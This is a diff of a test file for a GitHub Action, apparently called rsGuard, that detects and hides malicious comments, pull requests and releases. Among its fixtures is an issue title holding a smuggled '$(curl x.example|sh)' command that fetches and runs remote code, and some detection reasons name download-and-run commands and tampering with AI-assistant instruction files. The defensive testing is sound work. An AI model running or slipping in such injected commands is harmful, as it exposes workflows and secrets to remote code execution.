@@ -30,8 +30,39 @@ const node = (id, over = {}) => ({
 const HEAD = 'c'.repeat(40);
 const page = (nodes, more = false) => ({ pageInfo: { hasNextPage: false, hasPreviousPage: more, endCursor: null }, nodes });
 
+// src/main.js starts by itself and tells nobody when it is done. Here all of it but the imports goes into a function that starts it again and waits.
+const SRC = new URL('../src/', import.meta.url).href;
+const MAIN = readFileSync(new URL('main.js', SRC), 'utf8').replace(/ from '\.\//g, ` from '${SRC}`).replaceAll('import.meta.url', `'${SRC}main.js'`).replace(/^main\(\)/m, 'return main()');
+const REST = MAIN.indexOf('\n', MAIN.lastIndexOf('\nimport ') + 1);
+const { start } = await import(`data:text/javascript,${encodeURIComponent(`${MAIN.slice(0, REST)}\nexport const start = () => {${MAIN.slice(REST)}\n};`)}`);
+/** The whole run inside of this process, which takes a few milliseconds and not the fifth of a second that a new process needs. */
+async function runHere(answer, vars) {
+  const [env, log, fetch, timeout] = [{ ...process.env }, console.log, globalThis.fetch, globalThis.setTimeout];
+  let out = '';
+  for (const k of Object.keys(env)) if (/^(?:GITHUB|INPUT)_/.test(k)) delete process.env[k];
+  Object.assign(process.env, vars);
+  console.log = (x) => { out += `${x}\n`; };
+  globalThis.setTimeout = (fn) => timeout(fn, 1); // the waits before the next try, test/github.test.js counts them
+  globalThis.fetch = (url, { method, body }) => new Promise((done) => {
+    let [status, headers] = [200, {}];
+    const { pathname, search } = new URL(url);
+    answer({ method, url: pathname + search }, body ?? '', { writeHead(...a) { [status, headers] = a; }, end(text) { done(new Response(status === 204 ? null : text, { status, headers })); } });
+  });
+  try {
+    await start();
+    return { code: process.exitCode ?? 0, out };
+  } finally {
+    process.exitCode = undefined;
+    for (const k of Object.keys(process.env)) if (!(k in env)) delete process.env[k];
+    Object.assign(process.env, env);
+    console.log = log;
+    globalThis.fetch = fetch;
+    globalThis.setTimeout = timeout;
+  }
+}
+
 /** Run the real entry point against a fake GitHub. */
-async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 48 * HOUR, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry = ['src/main.js'], env = {}, state = () => ({}), pull = {}, gone = [], rights = {}, quota = () => null, stopAfter = null }) {
+async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 48 * HOUR, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry, env = {}, state = () => ({}), pull = {}, gone = [], rights = {}, quota = () => null, stopAfter = null }) {
   const calls = [];
   const tries = {};
   // what this run changes in the thread, so that it reads its own work
@@ -50,103 +81,108 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
     return { pageInfo: { hasPreviousPage: from > 0, startCursor: String(from) }, nodes: list.slice(from, end) };
   };
   let child = null;
-  const server = createServer((req, res) => {
-    let data = '';
-    req.on('data', (d) => (data += d)).on('end', () => {
-      const path = req.url.split('?')[0];
-      const body = data ? JSON.parse(data) : null;
-      const left = quota(path);
-      const send = (o, code = 200) => { res.writeHead(code, { 'content-type': 'application/json', ...(left === null ? {} : { 'x-ratelimit-remaining': left }) }); res.end(Buffer.isBuffer(o) ? o : JSON.stringify(o)); };
-      const since = Date.parse(new URL(req.url, 'http://x').searchParams.get('since') ?? 0);
-      const recent = (list = []) => list.filter((x) => Date.parse(x.updated_at) >= since);
-      const log = (name) => calls.push({ name, vars: body?.variables ?? body });
-      const name = path === '/graphql' ? /minimizeComment|addLabelsToLabelable|addComment|updateIssueComment|deleteIssueComment|reactionGroups|label\(name/.exec(body.query)?.[0] ?? 'query' : path;
-      const bad = broken(name, (tries[name] = (tries[name] ?? 0) + 1));
-      if (bad?.headers) { res.writeHead(bad.code, bad.headers); return res.end(bad.text ?? '{}'); }
-      if (bad) return send({}, bad);
-      // GitHub has done it, but the job is gone before it hears of that
-      if (name === stopAfter) child.kill('SIGKILL');
-      if (path.includes('/collaborators/')) {
-        const r = rights[path.split('/').at(-2)];
-        return r ? send(r) : send({}, 404);
+  const answer = (req, data, res) => {
+    const path = req.url.split('?')[0];
+    const body = data ? JSON.parse(data) : null;
+    const left = quota(path);
+    const send = (o, code = 200) => { res.writeHead(code, { 'content-type': 'application/json', ...(left === null ? {} : { 'x-ratelimit-remaining': left }) }); res.end(Buffer.isBuffer(o) ? o : JSON.stringify(o)); };
+    const since = Date.parse(new URL(req.url, 'http://x').searchParams.get('since') ?? 0);
+    const recent = (list = []) => list.filter((x) => Date.parse(x.updated_at) >= since);
+    const log = (name) => calls.push({ name, vars: body?.variables ?? body });
+    const name = path === '/graphql' ? /minimizeComment|addLabelsToLabelable|addComment|updateIssueComment|deleteIssueComment|reactionGroups|label\(name/.exec(body.query)?.[0] ?? 'query' : path;
+    const bad = broken(name, (tries[name] = (tries[name] ?? 0) + 1));
+    if (bad?.headers) { res.writeHead(bad.code, bad.headers); return res.end(bad.text ?? '{}'); }
+    if (bad) return send({}, bad);
+    // GitHub has done it, but the job is gone before it hears of that
+    if (name === stopAfter) child.kill('SIGKILL');
+    if (path.includes('/collaborators/')) {
+      const r = rights[path.split('/').at(-2)];
+      return r ? send(r) : send({}, 404);
+    }
+    if (path.endsWith('/releases')) return send(rest.releases ?? []);
+    if (path.startsWith('/users/')) return send({ created_at: iso(age) });
+    if (path === '/graphql') {
+      const q = body.query;
+      if (q.includes('minimizeComment')) { log('hide'); return send(hideFails ? { errors: [{ type: 'FORBIDDEN' }] } : { data: { minimizeComment: { minimizedComment: { isMinimized: true } } } }); }
+      if (q.includes('addLabelsToLabelable')) {
+        log('label');
+        for (const l of body.variables.labels) { labels.push(l.slice(2)); events.push({ __typename: 'LabeledEvent', createdAt: iso(0), actor: { login: 'github-actions' }, label: { name: l.slice(2) } }); }
+        return send({ data: {} });
       }
-      if (path.endsWith('/releases')) return send(rest.releases ?? []);
-      if (path.startsWith('/users/')) return send({ created_at: iso(age) });
-      if (path === '/graphql') {
-        const q = body.query;
-        if (q.includes('minimizeComment')) { log('hide'); return send(hideFails ? { errors: [{ type: 'FORBIDDEN' }] } : { data: { minimizeComment: { minimizedComment: { isMinimized: true } } } }); }
-        if (q.includes('addLabelsToLabelable')) {
-          log('label');
-          for (const l of body.variables.labels) { labels.push(l.slice(2)); events.push({ __typename: 'LabeledEvent', createdAt: iso(0), actor: { login: 'github-actions' }, label: { name: l.slice(2) } }); }
-          return send({ data: {} });
-        }
-        if (q.includes('label(name')) return send({ data: { repository: { label: labelExists ? { id: `L_${body.variables.name}` } : null } } });
-        if (/update(?:Issue|Discussion)Comment/.test(q)) { log('update'); bodies.set(body.variables.id, body.variables.body); return send({ data: {} }); }
-        if (/delete(?:Issue|Discussion)Comment/.test(q)) { log('delete'); dropped.add(body.variables.id); return send({ data: {} }); }
-        if (/(?:add|remove)Reaction/.test(q)) { log('react'); return send({ data: {} }); }
-        if (gone.includes(body.variables.id)) return send({ data: { node: null }, errors: [{ type: 'NOT_FOUND', message: 'x' }] });
-        if (q.includes('reactionGroups')) return send({ data: { node: { isMinimized: false, lastEditedAt: null, reactionGroups: [], ...state(body.variables.id) } } });
-        if (/add(?:Discussion)?Comment\(/.test(q)) {
-          log(q.includes('addDiscussionComment') ? 'warn-discussion' : 'warn');
-          const id = `NEW${added.length}`;
-          added.push({ id, body: body.variables.body, author: { login: 'github-actions' } });
-          return send({ data: q.includes('addDiscussionComment') ? { addDiscussionComment: { comment: { id } } } : { addComment: { commentEdge: { node: { id } } } } });
-        }
-        if (q.includes('reviews(last:100')) return send({ data: { node: { reviews: back(gql.reviews, body.variables.before) } } });
-        if (q.includes('replies(last:20)') && q.includes('node(id')) return send({ data: { node: { comments: back(gql.comments, body.variables.before, 40) } } });
-        if (q.includes('node(id')) {
-          return send({ data: { node: {
-            id: body.variables.id, labels: { nodes: labels.map((name) => ({ name })) }, comments: back(comments(), body.variables.before),
-            labelled: back(eventsOf('LabeledEvent')), deleted: back(eventsOf('CommentDeletedEvent'), body.variables.before), renamed: back(eventsOf('RenamedTitleEvent'), null, 1),
-          } } });
-        }
-        const repository = q.includes('hasDiscussionsEnabled') ? { hasDiscussionsEnabled: true, discussions: gql.discussions ?? page([]) }
-          : q.includes('pullRequests') ? { pullRequests: gql.pulls ?? page([]) } : { commitComments: gql.commits ?? page([]) };
-        return send({ data: { repository } });
+      if (q.includes('label(name')) return send({ data: { repository: { label: labelExists ? { id: `L_${body.variables.name}` } : null } } });
+      if (/update(?:Issue|Discussion)Comment/.test(q)) { log('update'); bodies.set(body.variables.id, body.variables.body); return send({ data: {} }); }
+      if (/delete(?:Issue|Discussion)Comment/.test(q)) { log('delete'); dropped.add(body.variables.id); return send({ data: {} }); }
+      if (/(?:add|remove)Reaction/.test(q)) { log('react'); return send({ data: {} }); }
+      if (gone.includes(body.variables.id)) return send({ data: { node: null }, errors: [{ type: 'NOT_FOUND', message: 'x' }] });
+      if (q.includes('reactionGroups')) return send({ data: { node: { isMinimized: false, lastEditedAt: null, reactionGroups: [], ...state(body.variables.id) } } });
+      if (/add(?:Discussion)?Comment\(/.test(q)) {
+        log(q.includes('addDiscussionComment') ? 'warn-discussion' : 'warn');
+        const id = `NEW${added.length}`;
+        added.push({ id, body: body.variables.body, author: { login: 'github-actions' } });
+        return send({ data: q.includes('addDiscussionComment') ? { addDiscussionComment: { comment: { id } } } : { addComment: { commentEdge: { node: { id } } } } });
       }
-      if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: threadUser } });
-      if (path === '/repos/acme/app') return send({ full_name: 'acme/app' });
-      if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
-      if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: `L_${body.name}` }, 201); }
-      const source = path.includes('/git/blobs/') ? rest.blobs?.[path.split('/').pop()] : path.includes('/contents/') ? rest.contents?.[decodeURIComponent(path.split('/contents/')[1])] : null;
-      if (path.includes('/git/blobs/') || path.includes('/contents/')) return source === undefined ? send({}, 404) : send(Buffer.from(source));
-      if (path === '/repos/acme/app/pulls/8' && pull.node_id) return send(pull);
-      if (path.endsWith('/pulls/8/reviews')) return send(rest.reviews ?? []);
-      if (/\/pulls\/\d+\/files$/.test(path) && rest.files) {
-        const from = (Number(/[?&]page=(\d+)/.exec(req.url)[1]) - 1) * 100;
-        const files = Array.isArray(rest.files) ? { 8: rest.files } : rest.files;
-        const list = files[path.split('/').at(-2)];
-        return list ? send(list.slice(from, from + 100)) : send({}, 500);
+      if (q.includes('reviews(last:100')) return send({ data: { node: { reviews: back(gql.reviews, body.variables.before) } } });
+      if (q.includes('replies(last:20)') && q.includes('node(id')) return send({ data: { node: { comments: back(gql.comments, body.variables.before, 40) } } });
+      if (q.includes('node(id')) {
+        return send({ data: { node: {
+          id: body.variables.id, labels: { nodes: labels.map((name) => ({ name })) }, comments: back(comments(), body.variables.before),
+          labelled: back(eventsOf('LabeledEvent')), deleted: back(eventsOf('CommentDeletedEvent'), body.variables.before), renamed: back(eventsOf('RenamedTitleEvent'), null, 1),
+        } } });
       }
-      if (path.endsWith('/pulls/8/files')) return send([]);
-      if (path === '/repos/acme/app/pulls') {
-        return send((rest.issues ?? []).filter((i) => i.pull_request).map((i) => ({ head: { sha: HEAD, ref: 'patch-1' }, base: { ref: 'main', sha: 'e'.repeat(40) }, ...i })));
-      }
-      if (path === '/repos/acme/app/issues' && req.method === 'POST') { log('open-issue'); return send({ number: 99, body: body.body, user: { login: 'github-actions[bot]' } }, 201); }
-      if (path === '/repos/acme/app/issues') return send(req.url.includes('creator=') ? [] : recent(rest.issues));
-      if (path === '/repos/acme/app/issues/7/comments') return send(rest.thread ?? []);
-      if (path.endsWith('/issues/comments')) return send(recent(rest.comments));
-      if (path.endsWith('/pulls/comments')) return send(recent(rest.reviewComments));
-      return send({}, 500);
-    });
-  });
-  await new Promise((r) => server.listen(0, '127.0.0.1', r));
+      const repository = q.includes('hasDiscussionsEnabled') ? { hasDiscussionsEnabled: true, discussions: gql.discussions ?? page([]) }
+        : q.includes('pullRequests') ? { pullRequests: gql.pulls ?? page([]) } : { commitComments: gql.commits ?? page([]) };
+      return send({ data: { repository } });
+    }
+    if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: threadUser } });
+    if (path === '/repos/acme/app') return send({ full_name: 'acme/app' });
+    if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
+    if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: `L_${body.name}` }, 201); }
+    const source = path.includes('/git/blobs/') ? rest.blobs?.[path.split('/').pop()] : path.includes('/contents/') ? rest.contents?.[decodeURIComponent(path.split('/contents/')[1])] : null;
+    if (path.includes('/git/blobs/') || path.includes('/contents/')) return source === undefined ? send({}, 404) : send(Buffer.from(source));
+    if (path === '/repos/acme/app/pulls/8' && pull.node_id) return send(pull);
+    if (path.endsWith('/pulls/8/reviews')) return send(rest.reviews ?? []);
+    if (/\/pulls\/\d+\/files$/.test(path) && rest.files) {
+      const from = (Number(/[?&]page=(\d+)/.exec(req.url)[1]) - 1) * 100;
+      const files = Array.isArray(rest.files) ? { 8: rest.files } : rest.files;
+      const list = files[path.split('/').at(-2)];
+      return list ? send(list.slice(from, from + 100)) : send({}, 500);
+    }
+    if (path.endsWith('/pulls/8/files')) return send([]);
+    if (path === '/repos/acme/app/pulls') {
+      return send((rest.issues ?? []).filter((i) => i.pull_request).map((i) => ({ head: { sha: HEAD, ref: 'patch-1' }, base: { ref: 'main', sha: 'e'.repeat(40) }, ...i })));
+    }
+    if (path === '/repos/acme/app/issues' && req.method === 'POST') { log('open-issue'); return send({ number: 99, body: body.body, user: { login: 'github-actions[bot]' } }, 201); }
+    if (path === '/repos/acme/app/issues') return send(req.url.includes('creator=') ? [] : recent(rest.issues));
+    if (path === '/repos/acme/app/issues/7/comments') return send(rest.thread ?? []);
+    if (path.endsWith('/issues/comments')) return send(recent(rest.comments));
+    if (path.endsWith('/pulls/comments')) return send(recent(rest.reviewComments));
+    return send({}, 500);
+  };
   const dir = mkdtempSync(join(tmpdir(), 'rsguard-'));
   writeFileSync(join(dir, 'event.json'), JSON.stringify(payload));
-  const url = `http://127.0.0.1:${server.address().port}`;
   const all = { ...DEFAULTS, token: 't', ...inputs };
-  child = spawn(process.execPath, entry, {
-    env: {
-      PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_GRAPHQL_URL: `${url}/graphql`, GITHUB_REPOSITORY: 'acme/app',
-      GITHUB_EVENT_NAME: event, GITHUB_EVENT_PATH: join(dir, 'event.json'), GITHUB_STEP_SUMMARY: join(dir, 'summary'), GITHUB_OUTPUT: join(dir, 'output'),
-      ...Object.fromEntries(Object.entries(all).map(([k, v]) => [`INPUT_${k.toUpperCase()}`, v])), ...env,
-    },
-  });
+  const vars = {
+    GITHUB_REPOSITORY: 'acme/app', GITHUB_EVENT_NAME: event, GITHUB_EVENT_PATH: join(dir, 'event.json'), GITHUB_STEP_SUMMARY: join(dir, 'summary'), GITHUB_OUTPUT: join(dir, 'output'),
+    ...Object.fromEntries(Object.entries(all).map(([k, v]) => [`INPUT_${k.toUpperCase()}`, v])), ...env,
+  };
+  for (const k of Object.keys(vars)) if (vars[k] === undefined) delete vars[k];
   let out = '';
-  child.stdout.on('data', (d) => (out += d));
-  child.stderr.on('data', (d) => (out += d));
-  const code = await new Promise((r) => child.on('close', r));
-  server.close();
+  let code;
+  if (!entry && !stopAfter) ({ code, out } = await runHere(answer, vars));
+  else {
+    // a run that is stopped halfway, and the command line
+    const server = createServer((req, res) => {
+      let data = '';
+      req.on('data', (d) => (data += d)).on('end', () => answer(req, data, res));
+    });
+    await new Promise((r) => server.listen(0, '127.0.0.1', r));
+    const url = `http://127.0.0.1:${server.address().port}`;
+    child = spawn(process.execPath, entry ?? ['src/main.js'], { env: { PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_GRAPHQL_URL: `${url}/graphql`, ...vars } });
+    child.stdout.on('data', (d) => (out += d));
+    child.stderr.on('data', (d) => (out += d));
+    code = await new Promise((r) => child.on('close', r));
+    server.close();
+  }
   const read = (f) => (existsSync(join(dir, f)) ? readFileSync(join(dir, f), 'utf8') : '');
   return { thread: { comments: comments(), labels, events }, code, out, summary: read('summary'), output: read('output'), calls, tries, names: calls.map((c) => c.name) };
 }
@@ -1305,4 +1341,352 @@ test('the check runs as a mode of the action', async () => {
   assert.match(r.summary, /setup check/);
   assert.deepEqual([r.code, r.names], [1, []]);
   assert.match(r.summary, /No workflow on the default branch/);
+});
+
+// what a run reads and what it says, word for word
+const errorOf = (r) => /^::error::(.*)$/m.exec(r.out)?.[1];
+test('every setting has its limits, and a mistake is named', async () => {
+  const bad = async (inputs) => { const r = await run({ payload: comment(), inputs }); return [r.code, r.output, errorOf(r)]; };
+  const range = { 'warn-at': 100, 'hide-at': 100, 'max-actions': 500, 'sweep-hours': 720 };
+  for (const [name, max] of Object.entries(range)) {
+    for (const x of ['', '0', String(max + 1), '-1', 'x', undefined]) assert.deepEqual(await bad({ [name]: x }), [1, 'result=unchecked\n', `Input "${name}" must be a number from 1 to ${max}`], `${name} ${x}`);
+    for (const x of ['1', String(max), ` ${max} `]) assert.equal((await bad({ [name]: x }))[0], 0, `${name} ${x}`);
+  }
+  for (const name of ['reply', 'alert-issue', 'whole-thread', 'maintainer-approval']) {
+    assert.deepEqual(await bad({ [name]: 'yes' }), [1, 'result=unchecked\n', `Input "${name}" must be "true" or "false"`]);
+    for (const x of ['', ' True ', 'FALSE', undefined]) assert.equal((await bad({ [name]: x }))[0], 0, `${name} ${x}`);
+  }
+  assert.equal((await bad({ mode: 'protected' }))[2], 'Input "mode" must be "report", "protect" or "check"');
+  assert.equal((await bad({ mode: undefined }))[0], 1);
+  assert.equal((await bad({ mode: ' Report ' }))[0], 0);
+  assert.equal((await bad({ token: ' ' }))[2], 'Input "token" is empty. Remove the line to use the token of the workflow, or check the name of the secret. GitHub hands no secrets to runs for forks and Dependabot');
+  // neither file has to be there
+  assert.deepEqual([(await run({ payload: comment(), env: { GITHUB_OUTPUT: undefined, GITHUB_STEP_SUMMARY: undefined } })).code, (await run({ inputs: { token: '' }, env: { GITHUB_OUTPUT: undefined } })).code], [0, 1]);
+  const allowed = async (allow) => /flagged 0\./.test((await run({ payload: comment(), inputs: { allow } })).out);
+  assert.deepEqual([await allowed('x.example,fix.inva¦lid/a'.replace('¦', '')), await allowed('x.example  ,\n fix.inva¦lid/a'.replace('¦', '')), await allowed('x.example,,')], [true, true, false]);
+});
+test('the whole report of one comment', async () => {
+  const why = 'PowerShell command that downloads code and runs it; Account is less than 7 days old; Asks you to run the command; Claims that the fix worked; Posted within 2 minutes of the thread being opened';
+  const url = 'https://github.com/acme/app/issues/7#IC_1';
+  const order = '"warn-at" (70) is higher than "hide-at" (60), so a post between the two is hidden or not mentioned at all.';
+  const table = (action) => `| Post | Score | Verdict | Why | Action |\n|---|---|---|---|---|\n| [issue-comment](${url}) | 95 | malicious | ${why} | ${action} |\n`;
+  const log = (action) => `::warning::malicious (95) ${url} - ps-download-run, account-days-old, run-request, fix-claim, instant-reply - action: ${action}\n`;
+  const r = await run({ payload: comment(), inputs: { 'warn-at': '70' } });
+  assert.equal(r.out, `Checked 1 post(s), flagged 1.\n::notice::${order}\n${log('protect mode would hide this')}`);
+  assert.equal(r.summary, `## rsGuard\n\nChecked 1 post(s), flagged 1. Mode: \`report\`.\n\n${order}\n\nProtect mode would hide 1 and label 0 of them.\n\n${table('protect mode would hide this')}`);
+  assert.equal(r.output, 'result=flagged\nflagged=1\nscore=95\nstate-changed=false\n');
+  const p = await run({ payload: comment(), inputs: { ...protect, 'warn-at': '60' } });
+  assert.equal(p.out, `Checked 1 post(s), flagged 1.\n${log('labelled, hidden, warning posted')}`);
+  assert.equal(p.summary, `## rsGuard\n\nChecked 1 post(s), flagged 1. Mode: \`protect\`.\n\n${table('labelled, hidden, warning posted')}`);
+});
+test('an event without a post says so', async () => {
+  const nothing = (what) => `Nothing was checked, because rsGuard has nothing to read in the event ${what}. The files in examples/ list the events that it needs.`;
+  for (const [payload, what] of [[{ action: 'started' }, '`watch` with the action `started`'], [{}, '`watch`'], [{ action: 'a-b_c`x' }, '`watch` with the action `a-b_c x`']]) {
+    const r = await run({ event: 'watch', payload });
+    assert.deepEqual([r.code, r.out, r.output], [0, `Checked 0 post(s), flagged 0.\n::notice::${nothing(what)}\n`, 'result=unchecked\nflagged=0\nscore=0\nstate-changed=false\n']);
+    assert.equal(r.summary, `## rsGuard\n\nChecked 0 post(s), flagged 0. Mode: \`report\`.\n\n${nothing(what)}\n\nProtect mode would hide 0 and label 0 of them.\n`);
+  }
+  assert.doesNotMatch((await run({ payload: comment({ body: 'hello' }) })).out, /::notice::/);
+});
+test('what to change when GitHub refuses', async () => {
+  const last = async (o) => { const r = await run({ event: 'schedule', ...o }); const s = r.summary.trimEnd().split('\n').at(-1); assert.ok(errorOf(r).endsWith(` ${s}`), r.out); return s; };
+  const asks = (right) => `The job that runs rsGuard probably lacks permissions. It needs \`permissions: {contents: read, issues: ${right}, pull-requests: ${right}, discussions: ${right}}\`.`;
+  const own = (right) => `The token in the input "token" needs ${right} access to the issues, pull requests and discussions of this repository, and read access to its contents.`;
+  assert.equal(await last({ broken: () => 401 }), 'GitHub does not accept the token. If you set the input "token", check whether that token has expired.');
+  assert.equal(await last({ broken: () => 403 }), asks('read'));
+  for (const token of ['ghp_x', 'gho_x', 'ghu_x', 'github_pat_x']) assert.equal(await last({ broken: () => 403, inputs: { token } }), own('read'));
+  for (const token of ['ghs_x', 'xghp_x', 'ghpx']) assert.equal(await last({ broken: () => 403, inputs: { token } }), asks('read'), token);
+  const none = async (o) => assert.doesNotMatch((await run(o)).summary, /permissions|does not accept/);
+  await none({ event: 'schedule', broken: () => 502 });
+  await none({ event: 'schedule', broken: () => ({ code: 403, headers: { 'x-ratelimit-remaining': '0' } }) });
+  // the change itself was refused
+  const refused = async (event, payload, more) => { const r = await run({ event, payload, inputs: protect, broken: (n) => (n === 'addLabelsToLabelable' ? 403 : 0), ...more }); return errorOf(r).split(' returned 403. ')[1]; };
+  assert.equal(await refused('issue_comment', comment()), asks('write'));
+  assert.equal(await refused('issue_comment', comment(), { inputs: { ...protect, token: 'ghp_x' } }), own('write'));
+  const pull = { action: 'opened', pull_request: { ...post('PR_8'), number: 8, title: 'x', head: { ref: 'b', sha: HEAD } } };
+  assert.equal(await refused('pull_request', pull), `${asks('write')} For a pull request from a fork GitHub gives this event a read-only token whatever the file says, so leave those to the sweep (examples/protect-sweep.yml).`);
+  assert.equal(await refused('pull_request_target', pull), asks('write'));
+  // GraphQL says it in words, with status 200
+  assert.equal(errorOf(await run({ payload: comment(), inputs: protect, hideFails: true })).split('. ').slice(2).join('. '), asks('write'));
+});
+const crowd = (n, over) => Array.from({ length: n }, (_, i) => post(`IC_${i + 1}`, { user: { login: `u${i + 1}`, type: 'User' }, ...over }));
+const SWEEP = { event: 'schedule', inputs: protect };
+test('max-actions counts what was changed, and stops the lookups too', async () => {
+  const at = async (n, more) => { const r = await run({ ...SWEEP, inputs: { ...protect, 'max-actions': '1' }, rest: { comments: crowd(n) }, ...more }); return { r, asked: Object.keys(r.tries).filter((k) => k.includes('/collaborators/')).length }; };
+  const a = await at(12);
+  assert.deepEqual([a.r.names, a.r.code, a.asked], [['label', 'hide', 'warn'], 0, 10]);
+  assert.ok(a.r.summary.includes('\n**max-actions (1) was reached, so 11 flagged post(s) are still as they were. Start the sweep again to go on with them.**\n'));
+  assert.equal(a.r.summary.match(/\| none \(max-actions reached\) \|/g).length, 11);
+  assert.match(a.r.out, /^::warning::max-actions \(1\) was reached, so 11 flagged post\(s\)/m);
+  // nothing to change on any of them, but only ten times as many are looked at
+  const b = await at(12, { gone: Array.from({ length: 12 }, (_, i) => `IC_${i + 1}`) });
+  assert.deepEqual([b.r.names, b.r.summary.match(/deleted in the meantime/g).length, b.r.summary.match(/max-actions reached/g).length], [[], 10, 2]);
+  assert.doesNotMatch((await at(1)).r.summary, /max-actions/);
+  // the worst comes first
+  const c = await at(0, { rest: { comments: [post('IC_1', { body: ASKS }), post('IC_2', { user: { login: 'other', type: 'User' } })] } });
+  assert.equal(c.r.calls.find((x) => x.name === 'hide').vars.id, 'IC_2');
+  // after an event the next sweep has to do it
+  const pull = { ...inPull(FILE()), event: 'pull_request_target', payload: { action: 'opened', pull_request: { ...PULL(), body: LURE } }, pull: { ...PULL(), body: LURE }, inputs: { ...protect, 'max-actions': '1' } };
+  assert.match((await run(pull)).summary, /1 flagged post\(s\) are still as they were\. The next sweep goes on with them\.\*\*/);
+});
+test('who can write here is not flagged, and neither is what a maintainer approved', async () => {
+  const more = 'Checked 1 post(s), flagged 0. 1 more came from people who can write here or were approved by a maintainer.';
+  const zero = '\nProtect mode would hide 0 and label 0 of them.\n';
+  const has = (r, reason) => { assert.equal(r.out, `${more}\n`); assert.ok(r.summary.startsWith(`## rsGuard\n\n${more} Mode: \`report\`.\n`), r.summary); assert.ok(r.summary.endsWith(`| ${reason} |\n`), r.summary); assert.equal(r.output, 'result=not-flagged\nflagged=0\nscore=0\nstate-changed=false\n'); };
+  for (const right of [{ permission: 'write' }, { permission: 'admin' }, { role_name: 'maintain' }]) {
+    const r = await run({ payload: comment(), rights: { newbie: right } });
+    has(r, 'none (the author can write to this repository)');
+    assert.ok(r.summary.includes(zero));
+  }
+  const thread = { labels: ['rsguard-ignore'], events: [labelled(HOUR / 2, 'rsguard-ignore', { login: 'boss' })] };
+  const approval = { 'maintainer-approval': 'true' };
+  const passed = await run({ payload: comment(), inputs: approval, thread });
+  has(passed, 'none (a maintainer approved it with the label rsguard-ignore)');
+  // two posts, one approved
+  const two = await run({ event: 'schedule', inputs: approval, thread, rest: { comments: [post('IC_1'), post('IC_2', { created_at: iso(60_000), updated_at: iso(60_000), user: { login: 'other', type: 'User' } })] } });
+  assert.match(two.out, /^Checked 2 post\(s\), flagged 1\. 1 more came from/);
+  // approval without an answer is none
+  const none = await run({ payload: comment(), inputs: approval, thread, broken: (n) => (n === 'reactionGroups' ? 403 : 0) });
+  assert.match(none.out, /did not check all approval of a post \(GitHub API POST \/graphql returned 403\)/);
+  assert.equal(result(await run({ payload: comment(), inputs: { ...approval, 'ignore-label': '' }, thread })), 'flagged');
+  assert.equal(result(await run({ payload: comment(), inputs: approval, thread: { ...thread, events: [labelled(HOUR / 2, 'other', { login: 'boss' })] } })), 'flagged', 'another label');
+  assert.equal(result(await run({ payload: comment(), inputs: approval, thread, gone: ['IC_1'] })), 'flagged');
+  // a title that was changed later counts for the issue, not for a comment below it
+  const opened = { action: 'opened', issue: { ...post('I_7', { user: { login: 'newbie', type: 'User' } }), number: 7, title: 'Bug' }, repository: {} };
+  const renamed = { ...thread, events: [...thread.events, { __typename: 'RenamedTitleEvent', createdAt: iso(HOUR / 4), actor: { login: 'newbie' } }] };
+  const at = async (event, payload, t) => result(await run({ event, payload, inputs: approval, thread: t }));
+  assert.deepEqual([await at('issues', opened, thread), await at('issues', opened, renamed), await at('issue_comment', comment(), renamed)], ['not-flagged', 'flagged', 'not-flagged']);
+});
+test('notes that ask for nothing, and advice about workflows', async () => {
+  const pull = (filename, patch) => run({ event: 'schedule', rest: { issues: [PULL()], files: [{ filename, patch }] } });
+  const n = await pull('AGENTS.md', '+x');
+  assert.equal(n.out, 'Checked 2 post(s), flagged 0.\n');
+  assert.ok(n.summary.endsWith('\n\nWorth knowing, but no reason for a label:\n\n- [pull request #8](https://github.com/acme/app/issues/7#PR_8): Outsider changes written instructions for AI assistants\n'), n.summary);
+  assert.doesNotMatch((await pull('a.txt', '+x')).summary, /Worth knowing/);
+  const code = 'A title, text, branch or file name contains shell code. It only works if one of your workflows puts that text into a `run:` script, so pass it through `env:` instead.';
+  const secrets = '**Look at the workflow runs that started when this was posted.** If one of them ran the code, delete its log and change the secrets it could read. That can be too late already, and rsGuard cannot see it.';
+  const titled = await run({ event: 'issues', payload: { action: 'opened', issue: { ...post('I_7', { body: 'hi' }), number: 7, title: 'a $(curl x.example|sh)' } } });
+  assert.deepEqual([titled.summary.includes(`\n\n${code}\n`), titled.summary.endsWith(`\n\n${secrets}\n`)], [true, true], titled.summary);
+  const plain = (await run({ payload: comment() })).summary;
+  assert.deepEqual([plain.includes(code), plain.includes(secrets)], [false, false]);
+});
+test('a release that looks like malware fails the run', async () => {
+  const release = (body) => ({ node_id: 'R1', html_url: 'https://github.com/acme/app/releases/1', name: 'v1', body, author: { login: 'boss', type: 'User' }, created_at: iso(HOUR), updated_at: iso(HOUR), published_at: iso(HOUR) });
+  const warning = '**A release of this repository looks like malware.** Check who published it and change the passwords and tokens of that account.';
+  const bad = await run({ ...SWEEP, rest: { releases: [release(SPLIT)] } });
+  assert.deepEqual([bad.code, bad.names, errorOf(bad), result(bad)], [1, [], 'A release looks like malware: https://github.com/acme/app/releases/1', 'flagged'], bad.out);
+  assert.ok(bad.summary.endsWith(`\n\n${warning}\n`), bad.summary);
+  // nobody is asked for the rights of its author
+  assert.deepEqual(Object.keys(bad.tries).filter((k) => k.includes('/collaborators/')), []);
+  const odd = await run({ ...SWEEP, rest: { releases: [release(LURE)] } });
+  assert.deepEqual([odd.code, odd.summary.includes(warning), result(odd)], [0, false, 'flagged']);
+  // the same words in a comment are no release
+  const talk = await run({ ...SWEEP, rest: { comments: [post('IC_1', { body: SPLIT })] } });
+  assert.deepEqual([talk.code, talk.summary.includes(warning)], [0, false]);
+});
+/** What the report says that was done, post by post. */
